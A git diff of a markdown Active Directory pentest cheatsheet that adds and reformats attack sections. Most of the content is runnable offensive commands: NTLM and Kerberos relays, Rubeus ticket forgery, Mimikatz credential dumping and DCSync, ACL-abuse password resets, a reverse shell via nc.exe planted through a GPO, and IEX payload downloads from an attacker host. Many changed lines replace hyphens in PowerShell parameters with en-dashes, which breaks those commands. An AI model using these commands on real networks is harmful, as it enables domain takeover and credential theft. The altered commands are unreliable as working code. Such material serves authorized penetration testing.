@@ -22,7 +22,7 @@ I will try to put as many links as possible at the end of the page to direct to 
 
 ### Internal audit mindmap
 
-[Insane mindmap](https://orange-cyberdefense.github.io/ocd-mindmaps/img/pentest_ad_dark_2022_11.svg) by [@M4yFly](https://twitter.com/M4yFly).
+{% embed url="https://orange-cyberdefense.github.io/ocd-mindmaps/img/mindmap_ad_dark_classic_2025.03.excalidraw.svg" %}
 
 ### Bypass AMSI
 
@@ -129,8 +129,8 @@ runas /netonly /user:DOMAIN\User1 cmd.exe
 
 What to do when you are plugged on the network without creds.
 
-* NTLM authentication capture on the wire with [Responder or Inveigh](/books/cheatsheets-82c/page/active-directory#bkmrk-responder-%2F-inveigh) poisoning, maybe in NTLMv1 ?
-* [Relay the NTLM authentications](/books/cheatsheets-82c/page/active-directory#bkmrk-ntlm-and-kerberos-re) to interesting endpoints, be careful to the signing
+* NTLM authentication capture on the wire with [Responder or Inveigh](active-directory.md#responder-inveigh) poisoning, maybe in NTLMv1 ?
+* [Relay the NTLM authentications](active-directory.md#ntlmrelayx) to interesting endpoints, be careful to the signing
   * SMB socks to list/read/write the shares
   * LDAP to dump the directory
   * LDAPS (or maybe SMB if signing not required) to add a computer account
@@ -168,12 +168,12 @@ Then sniff with Wireshark. When it is finish, save the trace in a `.pcap` file a
 python3 ./Pcredz -f extract.pcap
 ```
 
-* [Poison the DHCPv6](/books/cheatsheets-82c/page/active-directory#bkmrk-mitm6) answer to receive NTLM or Kerberos authentication
+* [Poison the DHCPv6](active-directory.md#mitm6) answer to receive NTLM or Kerberos authentication
   * NTLM auths can be relayed with `ntlmrelayx`
   * Kerberos auths can be relayed with `krbrelayx` to HTTP endpoints (ADCS, SCCM AdminService API)
 * Search for a domain account
   * Look for SMB Guest and null session, and LDAP null bind
-  * Perform RID cycling (look at the Active Directory - Python edition cheatsheet)
+  * Perform RID cycling
   * With SMB login bruteforce
   * With Kerbrute bruteforce
 
@@ -193,7 +193,7 @@ password
 P@ssw0rd
 ```
 
-* Look for juicy [CVEs](/books/cheatsheets-82c/page/active-directory#bkmrk-cves)
+* Look for juicy [CVEs](active-directory.md#cves)
 * Search for devices like printers, routers, or similar stuff with default creds
 
 In case a printer (or something similar) has an LDAP account, but use the `SASL` authentication family instead of `SIMPLE`, the classic LDAP passback exploitation with a `nc` server will not be sufficient to retrieve the credentials in clear text. Instead, use a custom LDAP server that only offer the weak `PLAIN` and `LOGIN` protocols. [This Docker](https://github.com/pedrojosenavasperez/ldap-passback-docker) permits to operate with weak protocols.
@@ -215,11 +215,86 @@ tshark -i any -f "port 389" \
 
 ### AD oriented
 
-* [CVE-2025-33073](https://www.synacktiv.com/publications/ntlm-reflection-is-dead-long-live-ntlm-reflection-an-in-depth-analysis-of-cve-2025) - NTLM Reflective relay
+* [Bypassing NTLM Signing Through Reauthentication](https://specterops.io/blog/2026/10/23/ldap-signing-bypass-ntlm-relay/)
+
+```bash
+ntlmrelayx.py -t ldap://<DC_IP> --reauth-bypass domain/user1:password --shadow-credentials --no-dump --no-da --no-acl -smb2support
+```
+
+* [KerberLoss and ResetNightmare](https://www.semperis.com/blog/identity-crisis-novel-vulnerabilities-leading-to-kerberos-downgrade-dos-and-full-domain-takeover/) - CVE-2026-25177/CVE-2026-27912
+
+```powershell
+# KerberLoss - DoS
+# Add an SPN with an invisible character (0xE0154)
+Set-ADComputer -Identity ServerC -ServicePrincipalNames @{Add="cifs/SERV$([char]::ConvertFromUtf32([int]"0xE0154"))ERB"}
+(Get-ADComputer ServerC -Properties serviceprincipalnames).serviceprincipalnames
+```
+
+```powershell
+# KerberLoss - SPN Hijacking
+(Get-ADComputer ServerC -Properties serviceprincipalnames).serviceprincipalnames
+
+./Rubeus.exe s4u /domain:$DOMAIN /user:ServerA$ /ticket:[...] /impersonateuser:$DOMAIN_ADMIN /msdsspn:"cifs/ServerB" /nowrap /dc:$DC
+./Rubeus.exe tgssub /ticket:[...] /impersonateuser:$DOMAIN_ADMIN /altservice:cifs/serverc /ptt /nowrap
+```
+
+```powershell
+# KerberLoss - Authentication downgrade
+# Add a duplicate SPN
+Set-ADComputer -Identity ServerC -ServicePrincipalNames @{Add="HOST/SERV$([char]::ConvertFromUtf32([int]"0xE0154"))ERB"}
+```
+
+```powershell
+# ResetNightmare
+. .\ResetNightmare.ps1
+
+Invoke-ResetNightmare `
+    -TargetAccount "DemoAdmin1" `
+    -TargetNewPassword "NewP4ss" `
+    -UPNUser "UPNUser" `
+    -UPNUserPassword "UPNUserP4ss"
+```
+
+* [BadSuccessor](https://www.akamai.com/blog/security-research/abusing-dmsa-for-privilege-escalation-in-active-directory)
+
+```powershell
+# With BadSuccessor.ps1
+BadSuccessor -mode check -Domain domain.local 
+BadSuccessor -mode exploit -Path <OU_DN> -Name "<DMSA_NAME>" -DelegatedAdmin "user1" -DelegateTarget "Administrator" -domain "domain.loca"
+
+# With SharpSuccessor
+.\SharpSuccessor.exe add /impersonate:Administrator /path:<OU_DN> /account:user1 /name:"<DMSA_NAME>"
+
+# Obtain a TGT
+    # Request a TGT as the current user context, in this case $USERNAME
+.\Rubeus.exe tgtdeleg /nowrap
+    # Then use that TGT to impersonate the dMSA account
+.\Rubeus.exe asktgs /targetuser:<DMSA_NAME> /service:krbtgt/domain.local /opsec /dmsa /nowrap /ptt /ticket:<TGT> /outfile:ticket.kirbi
+
+# Then either request a ST for a desired service as our targeted user (Administrator in that case)
+.\Rubeus.exe asktgs /user:<DMSA_NAME> /service:cifs/<DC_FQDN> /opsec /dmsa /nowrap /ptt /ticket:<TGT>
+```
+
+* [Ghost SPN](https://www.semperis.com/blog/exploiting-ghost-spns-and-kerberos-reflection-for-smb-server-privilege-elevation/) - CVE-2025-58726
+
+```powershell
+#Create a DNS record matching the ghost SPN, and pointing to the attacker IP
+Invoke-DNSUpdate -DNSType A -DNSName $GHOST -DNSData <attacker_IP>
+
+#Trigger a Kerberos authentication from the target
+PetitPotam.exe -u user1 -p password -d domain.local -dc-ip <DC_IP> <attacker_IP> <target_IP>
+
+#Reflective relay the Kerberos authentication to the target
+KrbRelayEx.exe -spn cifs/target.domain.local -exec "whoami.exe" -redirecthost <target_IP>
+```
+
+* [NTLM Reflective relay](https://www.synacktiv.com/publications/ntlm-reflection-is-dead-long-live-ntlm-reflection-an-in-depth-analysis-of-cve-2025) - CVE-2025-33073
 
 Permits to relay a SMB authentication from a machine to itself, with SYSTEM privileges thanks to Local NTLM authentication. SMB signing must not be enforced **to relay from SMB to SMB**.
 
 If services such as WinRM/S, MSSQL, or HTTP/S are active on the machine (Windows Servers or ADCS PKI, for example), relaying is still possible, even with signing or EPA enabled! Only a complete patch truly blocks it. **The only exceptions are LDAPS and RPC**.
+
+See evolutions here [part 1](https://www.synacktiv.com/en/publications/bypassing-windows-authentication-reflection-mitigations-for-system-shells-part-1) and here [part 2](https://www.synacktiv.com/en/publications/bypassing-windows-authentication-reflection-mitigations-for-system-shells-part).
 
 ```bash
 #Check if a computer is vulnerable
@@ -227,7 +302,7 @@ nxc smb <target> -u user1 -p password -M ntlm_reflection
 
 #Setup DNS
 dnstool.py -u 'domain.local\user1' -p password -a add -r $TARGET_NETBIOS1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA -d <attacker_IP> <DC_IP>
-	# Or, to target any computer
+    # Or, to target any computer
 dnstool.py -u 'domain.local\user1' -p password -a add -r localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA -d <attacker_IP> <DC_IP>
 
 #Coerce
@@ -238,6 +313,7 @@ ntlmrelayx.py -t <target_FQDN> -smb2support -socks
 ntlmrelayx.py -t mssql://<target_FQDN> -smb2support -socks
 ntlmrelayx.py -t winrms://<target_FQDN> -smb2support -socks
 ```
+
 * SPNEGO RCE (CVE-2022-37958) - No public POC for the moment
 * [PetitPotam pre-auth](https://github.com/topotam/PetitPotam) (CVE-2022-26925)
 
@@ -350,10 +426,17 @@ python3.exe CVE-2023-23397.py --path '\\<attacker_IP>\'
 
 Before sending the email, run Inveigh to intercept the NTLM hash.
 
+* [PrivExchange](https://dirkjanm.io/abusing-exchange-one-api-call-away-from-domain-admin/)
+
+```bash
+ntlmrelayx.py -t ldap://<DC_IP> --escalate-user user1
+privexchange.py -ah <attacker_IP> <Exchange_FQDN> -u user1 -p password -d domain.local
+```
+
 ### For local privesc
 
 * [CVE-2022-41057](https://bugs.chromium.org/p/project-zero/issues/detail?id=2346)
-* [KrbRelayUp](/books/cheatsheets-82c/page/active-directory#bkmrk-krbrelayup)
+* [KrbRelayUp](active-directory.md#krbrelayup)
 * [SpoolFool](https://github.com/ly4k/SpoolFool) (CVE-2022-21999)
 
 ```powershell
@@ -396,11 +479,11 @@ Get-DomainSID
 (Get-DomainPolicy)."system access"
 ```
 
-#### Another domain
+#### Another Domain
 
 ```powershell
 #PowerView
-Get-NetDomain -Domain domain.local
+Get-NetDomain –Domain domain.local
 
 #AD Module
 Get-ADDomain -Identity domain.local
@@ -416,7 +499,7 @@ Get-NetDomainController
 #AD Module
 Get-ADDomainController
 
-Get-NetDomainController -Domain domain.local
+Get-NetDomainController –Domain domain.local
 Get-ADDomainController -DomainName domain.local -Discover
 ```
 
@@ -454,7 +537,7 @@ Get-ADUser -Filter 'Description -like "*password*"' -Properties Description | se
 Needs local admin rights on the target
 
 ```powershell
-Get-NetLoggedon -ComputerName <target>
+Get-NetLoggedon –ComputerName <target>
 ```
 
 #### Locally logged users on a machine
@@ -470,7 +553,7 @@ Get-LoggedonLocal -ComputerName <target>
 Needs administrative rights and remote registry on the target
 
 ```powershell
-Get-LastLoggedOn -ComputerName <target>
+Get-LastLoggedOn –ComputerName <target>
 ```
 
 ### User hunting
@@ -478,7 +561,7 @@ Get-LastLoggedOn -ComputerName <target>
 #### Find machine where the user has admin privs
 
 ```powershell
-Find-LocalAdminAccess -Verbose
+Find-LocalAdminAccess –Verbose
 ```
 
 If the RPC or SMB ports are blocked, see `Find-WMILocalAdminAccess.ps1` and `Find-PSRemotingLocalAdminAccess.ps1` to use WMI or PowerShell Remoting
@@ -486,7 +569,7 @@ If the RPC or SMB ports are blocked, see `Find-WMILocalAdminAccess.ps1` and `Fin
 #### Find local admins on the domain machines
 
 ```powershell
-Invoke-EnumerateLocalAdmin -Verbose
+Invoke-EnumerateLocalAdmin –Verbose
 ```
 
 #### Find machines where specific users or groups have sessions
@@ -496,7 +579,7 @@ Invoke-UserHunter #Admins
 Invoke-UserHunter -GroupName "<group_target>"
 ```
 
-#### Check local admin access for the current user where the targets are found
+#### Check local admin access for the current user where the target are found
 
 ```powershell
 Invoke-UserHunter -CheckAccess
@@ -507,7 +590,7 @@ Invoke-UserHunter -CheckAccess
 ```powershell
 #PowerView
 Get-NetComputer
-Get-NetComputer -OperatingSystem "*Server 2016*"
+Get-NetComputer –OperatingSystem "*Server 2016*"
 Get-NetComputer -FullData
 
 #AD Module
@@ -524,7 +607,7 @@ Get-ADComputer -Filter * -Properties *
 ```powershell
 #PowerView
 Get-NetGroup
-Get-NetGroup -FullData
+Get-NetGroup –FullData
 
 #AD Module
 Get-ADGroup -Filter * | select Name 
@@ -555,7 +638,7 @@ Get-ADGroupMember -Identity "<group>" -Recursive
 
 ```powershell
 #PowerView
-Get-NetGroup -MemberIdentity "user1"
+Get-NetGroup –MemberIdentity "user1"
 
 #AD Module
 Get-ADPrincipalGroupMembership -Identity "user1"
@@ -578,14 +661,14 @@ Get-NetLocalGroup -ComputerName <target> -Recurse
 #### Find shares on the domain
 
 ```powershell
-Invoke-ShareFinder -Verbose
+Invoke-ShareFinder –Verbose
 ```
 
 #### Sensitive files on the domain
 
 ```powershell
-Invoke-FileFinder -Verbose
-Invoke-FileFinder -Verbose -Include "*pass*"
+Invoke-FileFinder –Verbose
+Invoke-FileFinder –Verbose -Include "*pass*"
 ```
 
 Or with Snaffler
@@ -595,7 +678,7 @@ Or with Snaffler
 ```powershell
 #Snaffle all the computers in the domain
 ./Snaffler.exe -d domain.local -c <DC> -s
-	#Send the result to a file
+    #Send the result to a file
 ./Snaffler.exe -d domain.local -c <DC> -o res.log
 
 #Snaffle specific computers
@@ -635,7 +718,7 @@ Get-NetGPOGroup
 #### Users which are in a local group of a machine using GPOs
 
 ```powershell
-Find-GPOComputerAdmin -Computername <target>
+Find-GPOComputerAdmin –Computername <target>
 ```
 
 #### Machine where an user is member of a local group using GPOs
@@ -643,8 +726,6 @@ Find-GPOComputerAdmin -Computername <target>
 ```powershell
 Find-GPOLocation -Identity user1 -Verbose
 ```
-
-More advanced GPO enumeration techniques, allowing BloodHound ingestion, are presented in the Active Directory - Python edition cheatsheet.
 
 ### Organisation Units
 
@@ -668,12 +749,14 @@ Get-NetGPO -GPOname "{<OU_ID>}"
 Get-GPO -Guid <OU_ID> #(GroupPolicy module)
 ```
 
+More advanced GPO enumeration techniques, allowing BloodHound ingestion, are presented in the Active Directory - Python edition cheatsheet.
+
 ### DACLs
 
 #### All ACLs associated to an object (inbound)
 
 ```powershell
-Get-ObjectAcl -Identity user1 -ResolveGUIDs
+Get-ObjectAcl -Identity user1 –ResolveGUIDs
 (Get-ObjectAcl | Where-Object {$_.ObjectSid -match "<object_SID>"})
 ```
 
@@ -690,6 +773,12 @@ Get-ObjectAcl -ResolveGUIDs | ? {$_.SecurityIdentifier -match "user1"}
 
 ```powershell
 Get-PathAcl -Path "\\dc.domain.local\sysvol"
+```
+
+#### Interesting ACLs in the domain
+
+```powershell
+Get-DomainObjectAcl -SearchBase "DC=domain,DC=local" -SearchScope Base -ResolveGUIDs -DomainController dc.domain.local -Domain domain.local | ?{($_.ObjectAceType -match 'replication-get') -or ($_.ActiveDirectoryRights -match 'GenericAll')} | ForEach-Object {$_ | Add-Member NoteProperty 'IdentityName' $(Convert-SidToName $_.SecurityIdentifier -DomainController dc.domain.local -Domain domain.local);$_}
 ```
 
 ### Trusts
@@ -717,11 +806,11 @@ Get-ADTrust
 ```powershell
 #PowerView
 Get-NetForest
-Get-NetForest -Forest domain.local
+Get-NetForest –Forest domain.local
 
 #AD Module
 Get-ADForest
-Get-ADForest -Identity domain.local
+Get-ADForest –Identity domain.local
 ```
 
 #### All domains in the current forest
@@ -729,7 +818,7 @@ Get-ADForest -Identity domain.local
 ```powershell
 #PowerView
 Get-NetForestDomain
-Get-NetForestDomain -Forest domain.local
+Get-NetForestDomain –Forest domain.local
 
 #AD Module
 (Get-ADForest).Domains
@@ -740,7 +829,7 @@ Get-NetForestDomain -Forest domain.local
 ```powershell
 #PowerView
 Get-NetForestCatalog
-Get-NetForestCatalog -Forest domain.local
+Get-NetForestCatalog –Forest domain.local
 
 #AD Module
 Get-ADForest | select -ExpandProperty GlobalCatalogs
@@ -751,7 +840,7 @@ Get-ADForest | select -ExpandProperty GlobalCatalogs
 ```powershell
 #PowerView
 Get-NetForestTrust
-Get-NetForestTrust -Forest domain.local
+Get-NetForestTrust –Forest domain.local
 
 #AD Module
 Get-ADTrust -Filter 'msDS-TrustForestTrustInfo -ne "$null"'
@@ -878,7 +967,6 @@ SOAPHound.exe --showstats -c c:\temp\cache.txt
 
 #Collect data
 SOAPHound.exe -c c:\temp\cache.txt --bhdump -o c:\temp\bloodhound-output
-
 #For larger domain, if timeout errors are encountered
 SOAPHound.exe -c c:\temp\cache.txt --bhdump -o c:\temp\bloodhound-output --autosplit --threshold 1000
 
@@ -901,7 +989,7 @@ MSSQLHound.ps1 -OutputFormat BloodHound -UserID user1 -Password password -Domain
 
 ### AD Miner
 
-[AD Miner](https://github.com/Mazars-Tech/AD\_Miner) is another solution to display BloodHound data into a web based GUI. It is usefull for its **Smartest paths** feature that permits to display the, sometimes longer, but simpler compromission path (for example, when the shortest path implies a `ExecuteDCOM` edge).
+[AD Miner](https://github.com/Mazars-Tech/AD_Miner) is another solution to display BloodHound data into a web based GUI. It is usefull for its **Smartest paths** feature that permits to display the, sometimes longer, but simpler compromission path (for example, when the shortest path implies a `ExecuteDCOM` edge).
 
 ## Local Privesc
 
@@ -947,7 +1035,7 @@ run msiexec /i BeaconInstaller.msi /q /n
 
 ### Impersonation attacks / Potatoes
 
-[Full article here](/books/windows-sNL/page/in-the-potato-family-i-want-them-all)
+{% embed url="https://hideandsec.sh/books/windows-sNL/page/in-the-potato-family-i-want-them-all" %}
 
 ### KrbRelayUp
 
@@ -990,7 +1078,7 @@ Similar to KrbRelayUp, but relay from WebDAV to LDAP.
 
 ### Massive local privesc cheatsheet
 
-[PayloadAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Windows%20-%20Privilege%20Escalation.md)
+{% embed url="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Windows%20-%20Privilege%20Escalation.md" %}
 
 ### Escape JEA
 
@@ -1098,10 +1186,10 @@ Invoke-Command -Credential $cred -ComputerName (Get-Content ./listServers.txt)
 
 ```powershell
 #Script block
-Invoke-Command -Scriptblock {Get-Process} -ComputerName Server01, Server02
+Invoke-Command –Scriptblock {Get-Process} -ComputerName Server01, Server02
 
 #Script from file
-Invoke-Command -FilePath .\Invoke-Mimikatz.ps1 -ComputerName Server01
+Invoke-Command –FilePath .\Invoke-Mimikatz.ps1 -ComputerName Server01
 ```
 
 #### Execute locally loaded function to remote
@@ -1133,12 +1221,53 @@ schtasks /create /S <target>.domain.local /SC Weekly /RU "NT Authority\SYSTEM" /
 schtasks /Run /S <target>.domain.local /TN "STCheck"
 ```
 
+### RDP
+
+#### Brute force
+
+```bash
+netexec rdp <target_IP> -u users.txt -p passwords.txt --no-bruteforce
+```
+
+#### Connection
+
+```powershell
+mstsc.exe /v:<target_IP>
+
+# With PtH
+Rubeus.exe createnetonly /program:powershell.exe /show
+    # In the spawned PowerShell
+Rubeus.exe asktgt /user:user1 /rc4:<NT_hash> /domain:domain.local /ptt
+mstsc.exe /restrictedAdmin
+
+# Without a GUI
+.\SharpRDP.exe computername=<target_IP> command=<cmd> username=domain\user1 password=password
+```
+
+### DCOM
+
+One technique is to redirect the output to a file on the target:
+
+```powershell
+$command = "$CMD 1> \\127.0.0.1\ADMIN$\result.txt 2>&1"
+$handle = [System.Activator]::CreateInstance([Type]::GetTypeFromProgID("MMC20.Application","<target_IP>"))
+$handle.Document.ActiveView.ExecuteShellCommand('%COMSPEC%', $null, "/Q /c $command", '7')
+```
+
+More complex techniques avoid writing anything to disk. For example, the [PowerExec](https://github.com/tmenochet/PowerExec) script uses an SMB named pipe established to a remote system to deliver a payload and retrieve its output:
+
+```powershell
+IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/tmenochet/PowerExec/master/PowerExec.ps1')
+$payload = [ScriptBlock]{IEX (New-Object Net.WebClient).DownloadString('http://<attacker_IP>/pwn.ps1')}
+Invoke-PowerExec -ComputerList $TARGET_ADDR -ScriptBlock $payload -Method SmbDcom
+```
+
 ### Credentials gathering / Mimikatz
 
 #### Dump creds
 
 ```powershell
-#Dump LSASS credentials on a local machine
+#Dump LSASS credentials on a local machine.
 Invoke-Mimikatz -DumpCreds
 Invoke-Mimikatz -Command '"privilege::debug" "token::elevate" "sekurlsa::logonpasswords"'
 
@@ -1157,7 +1286,7 @@ Invoke-Mimikatz -Command '"lsadump::secrets"'
 .\get_pdf.exe 1
 python3.exe get_bootkey.py
 
-#Dump credentials on multiple remote machines
+#Dump credentials on multiple remote machines.
 Invoke-Mimikatz -DumpCreds -ComputerName @("Server01","Server02")
 
 #Make a DCSync attack on all the users
@@ -1173,6 +1302,7 @@ Invoke-Mimikatz -Command '"lsadump::dcsync /domain:domain.local /all"'
 #Backup the private key and the certificate of the Root CA, and forge Golden Certificates for all the users
 #Authenticate with all the certificate via PKINIT to obtain the TGTs and extract the hashes with UnPAC-The-Hash
 certsync -u administrator -p 'password' -d domain.local -dc-ip <DC_IP>
+
     #Provide the CA .pfx if it has been obtained with another way
 certsync -u administrator -p 'password' -d domain.local -dc-ip <DC_IP> -ca-pfx CA.pfx
 ```
@@ -1223,7 +1353,7 @@ Or here, to decrypt user's master keys with a domain backup key, and use them to
 
 #### Lazagne
 
-To retrieve maximum creds.
+To retrieve maximum creds
 
 ```batch
 ./lazagne.exe all
@@ -1301,7 +1431,7 @@ And more recently, [PPLmedic](https://github.com/itm4n/PPLmedic)
 
 ### Pass the Challenge
 
-This technique permits to retrieve the NT hashes from a LSASS dump when Credential Guard is in place. This[ modified version of Pypykatz](https://github.com/ly4k/Pypykatz) must be used to parse the LDAP dump. Full explains [here](https://research.ifcr.dk/pass-the-challenge-defeating-windows-defender-credential-guard-31a892eee22).
+This technique permits to retrieve the NT hashes from a LSASS dump when Credential Guard is in place. This[ modified version of Pypykatz](https://github.com/ly4k/Pypykatz) must be used to parse the LSASS dump. Full explains [here](https://research.ifcr.dk/pass-the-challenge-defeating-windows-defender-credential-guard-31a892eee22).
 
 #### NTLMv1
 
@@ -1315,7 +1445,6 @@ python3 -m pypykatz lsa minidump lsass.DMP -p msv
 
 #Retrieve the NTLMv1 hash
 ./PassTheChallenge.exe nthash <context handle>:<proxy info> <encrypted blob>
-
 #Crack the NTLMv1 hash on crack.sh to retrieve the NT hash
 ```
 
@@ -1396,7 +1525,7 @@ Invoke-Command -ScriptBlock{mkdir /tmp; iwr http://<attacker_IP>/Invoke-HelloWor
 
 ```powershell
 #List all tokens on the machine
-Invoke-TokenManipulation -ShowAll
+Invoke-TokenManipulation –ShowAll
 
 #List all unique, usable tokens on the machine
 Invoke-TokenManipulation -Enumerate
@@ -1462,7 +1591,7 @@ Koh.exe monitor <SID>
 Koh.exe capture
 ```
 
-* Client part (only available as Cobalt Strike BOF for the moment)
+* Client part (only available as Cobalt Strik BOF for the moment)
 
 ```powershell
 #List captured tokens
@@ -1494,7 +1623,9 @@ How to deal with the **Active Directory Integrated DNS** and redirect the NTLM a
 * But it is not possible to change or delete a record we are not owning
 * By default, the DNS will be used first for name resolution in the AD, and then NBT-NS, LLMNR, etc
 
+{% hint style="info" %}
 If the **wilcard record** (\*) doesn't exist, we can create it and all the authentications will arrive on our listener, except if the WPAD configuration specifically blocks it.
+{% endhint %}
 
 #### Wildcard attack with Powermad
 
@@ -1556,7 +1687,7 @@ powershell -c "iex (new-object system.net.webclient).downloadstring('http://<att
 
 #### SCCM / MECM - PXE boot
 
-Check the dedicated [page](/books/cheatsheets-82c/page/system-center-configuration-manager).
+Check the dedicated page.
 
 #### WSUS
 
@@ -1642,7 +1773,7 @@ Everything is explained [here](https://www.thehacker.recipes/ad/movement/domain-
 
 ```powershell
 #PowerView
-Get-NetUser -SPN
+Get-NetUser –SPN
 
 #ActiveDirectory module
 Get-ADUser -Filter {ServicePrincipalName -ne "$null"} -Properties ServicePrincipalName
@@ -1756,8 +1887,6 @@ If a principal can authent without pre-authentication (like AS-REP Roasting), it
 
 If no principal without pre-authentication are present, it is still possible to intercept the **AS-REQ requests** on the wire (with ARP spoofing for example), and replay them to kerberoast.
 
-**WARNING : `RoastInTheMiddle.exe` is only a PoC for the moment, be carefull with it in prod environment !**
-
 ```powershell
 ./RoastInTheMiddle.exe /listenip:<attacker_IP> /spns:users.txt /targets:<target_IP_1>,<target_IP_2> /dcs:<DC_IP_1>,<DC_IP_2>
 ```
@@ -1803,7 +1932,7 @@ And the crack result (which is the DES session key) with the "Kirbi missing sess
 #### Enumerate users
 
 ```powershell
-#UPowerView:
+#PowerView:
 Get-DomainUser -PreauthNotRequired -Verbose
 
 #AD module:
@@ -1815,7 +1944,7 @@ Get-ADUser -Filter {DoesNotRequirePreAuth -eq $True} -Properties DoesNotRequireP
 ```powershell
 .\Rubeus.exe asreproast /user:<target> /domain:domain.local /format:hashcat
 
-#To enumerate AS-REP roastable users through LDAP
+#The enumerate AS-REP roastable users through LDAP
 .\Rubeus.exe asreproast /creduser:"domain.local\user1" /credpassword:"password" /domain:domain.local /format:hashcat
 ```
 
@@ -1827,10 +1956,10 @@ It is possible to force DES, if it is allowed:
 
 #### Disable Kerberos Preauth
 
-With PowerView, with enough privileges it is possible to perform targeted AS-REP roasting.
+With PowerView, with enough privileges it is possible to perform targeted AS-REP roasting
 
 ```powershell
-Set-DomainObject -Identity user1 -XOR @{useraccountcontrol=4194304} -Verbose
+Set-DomainObject -Identity user1 -XOR @{useraccountcontrol=4194304} –Verbose
 Get-DomainUser -PreauthNotRequired -Verbose
 ```
 
@@ -1921,7 +2050,8 @@ bloodyAD --host <DC_IP> -u "priv_usr" -p password set object "CN=low_priv,CN=Use
 
 #### On any objects
 
-##### WriteOwner
+{% tabs %}
+{% tab title="WriteOwner" %}
 With this rights on a user it is possible to become the "owner" (**Grant Ownership**) of the account and then change our ACLs against it
 
 ```powershell
@@ -1932,8 +2062,9 @@ Add-ObjectAcl -TargetIdentity <target> -PrincipalIdentity user1 -Rights ResetPas
 $cred = ConvertTo-SecureString "Password123!" -AsPlainText -force                  
 Set-DomainUserPassword -Identity <target> -accountpassword $cred
 ```
+{% endtab %}
 
-##### WriteDacl
+{% tab title="WriteDacl" %}
 With this rights we can modify our ACLs against the target, and give us **GenericAll** for example
 
 ```powershell
@@ -1953,10 +2084,13 @@ $dsEntry.PsBase.Options.SecurityMasks = 'Dacl'
 $dsEntry.PsBase.ObjectSecurity.AddAccessRule($ACE)
 $dsEntry.PsBase.CommitChanges()
 ```
+{% endtab %}
+{% endtabs %}
 
 #### On an user
 
-##### WriteProperty
+{% tabs %}
+{% tab title="WriteProperty" %}
 * ShadowCredentials
 
 ```powershell
@@ -1984,7 +2118,9 @@ Get-DomainUser -Identity <target> | select serviceprincipalname
 Get-ADUser -Identity <target> -Properties ServicePrincipalName | select ServicePrincipalName
 ```
 
-**New SPN must be unique in the domain**
+{% hint style="danger" %}
+New SPN must be unique in the domain
+{% endhint %}
 
 ```powershell
 #Set the SPN
@@ -1998,8 +2134,9 @@ New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentL
     #From PowerView
 Request-SPNTicket
 ```
+{% endtab %}
 
-##### User-Force-Change-Password
+{% tab title="User-Force-Change-Password" %}
 With enough permissions on a user, we can change his password
 
 ```powershell
@@ -2010,10 +2147,13 @@ $pass = ConvertTo-SecureString "Password123!" -AsPlainText -Force
 $cred = New-Object System.Management.Automation.PSCredential("domain\user1", $pass)
 Set-DomainUserPassword "<target>" -AccountPassword $UserPassword -Credential $cred
 ```
+{% endtab %}
+{% endtabs %}
 
 #### On a computer
 
-##### WriteProperty
+{% tabs %}
+{% tab title="WriteProperty" %}
 * ShadowCredentials
 
 ```powershell
@@ -2021,8 +2161,9 @@ Whisker.exe add /target:<target> /domain:domain.local /dc:dc.domain.local /path:
 ```
 
 * Kerberos RBCD
+{% endtab %}
 
-##### AllExtendedRights
+{% tab title="AllExtendedRights" %}
 * ReadLAPSPassword
 
 ```powershell
@@ -2035,9 +2176,13 @@ Get-DomainComputer <target>.domain.local -Properties ms-mcs-AdmPwd,displayname,m
 ```powershell
 ./GMSAPasswordReader.exe --accountname gmsaAccount
 ```
+{% endtab %}
+{% endtabs %}
+
 #### On a RODC
 
-##### GenericWrite
+{% tabs %}
+{% tab title="GenericWrite" %}
 * Obtain local admin access
 
 Change the `managedBy` attribute value and add a controlled user. He will automatically gain admin rights.
@@ -2053,8 +2198,9 @@ Set-DomainObject -Identity RODC-Server$ -Set @{'msDS-RevealOnDemandGroup'=@('CN=
 #If needed, remove the admin from the msDS-NeverRevealGroup attribute
 Set-DomainObject -Identity RODC-Server$ -Clear 'msDS-NeverRevealGroup'
 ```
+{% endtab %}
 
-##### WriteProperty
+{% tab title="WriteProperty" %}
 **WriteProperty** on the `msDS-NeverRevealGroup` and `msDS-RevealOnDemandGroup` lists is sufficient to modify them. Obtain the `krbtgt_XXXXX` key is still needed to forge RODC Golden Ticket.
 
 ```powershell
@@ -2064,10 +2210,13 @@ Set-DomainObject -Identity RODC-Server$ -Set @{'msDS-RevealOnDemandGroup'=@('CN=
 #If needed, remove the admin from the msDS-NeverRevealGroup attribute
 Set-DomainObject -Identity RODC-Server$ -Clear 'msDS-NeverRevealGroup'
 ```
+{% endtab %}
+{% endtabs %}
 
 #### On a group
 
-##### WriteProperty/AllExtendedRights/GenericWrite Self
+{% tabs %}
+{% tab title="WriteProperty/AllExtendedRights/GenericWrite Self" %}
 With one of this rights we can add a new member to the group
 
 ```powershell
@@ -2075,10 +2224,13 @@ net group <target_group> user1 /add
 # With PowerView
 Add-DomainGroupMember -Identity '<target_group>' -Members 'user1'
 ```
+{% endtab %}
+{% endtabs %}
 
 #### On a GPO
 
-##### WriteProperty on a GPO
+{% tabs %}
+{% tab title="WriteProperty on a GPO" %}
 We can create an "evil" GPO with a scheduled task for example
 
 ```powershell
@@ -2088,8 +2240,9 @@ New-GPOImmediateTask -Verbose -Force -TaskName 'Update' -GPODisplayName 'weakGPO
 #With SharpGPOAbuse
 ./SharpGPOAbuse.exe --AddComputerTask --TaskName "Update" --Author Administrator --Command "cmd.exe" --Arguments "/c /tmp/nc.exe attacker_ip 4545 -e powershell" --GPOName "weakGPO" 
 ```
+{% endtab %}
 
-##### CreateChild on Policies Cn + WriteProperty on an OU
+{% tab title="CreateChild on Policies Cn + WriteProperty on an OU" %}
 It is possible to create a fully new GPO and link it to an existing OU
 
 ```powershell
@@ -2099,19 +2252,21 @@ Set-GPPrefRegistryValue -Name "New GPO" -Context Computer -Action Create -Key "H
 ```
 
 After GPO refresh on the OU's machines, when the machines will restart the payload will be executed
+{% endtab %}
 
-##### Manage Group Policy Links
-
+{% tab title="Manage Group Policy Links" %}
 This section is presented in the Active Directory - Python edition cheatsheet.
+{% endtab %}
+{% endtabs %}
 
 #### On an OU
 
-##### GenericWrite
-
+{% tabs %}
+{% tab title="GenericWrite" %}
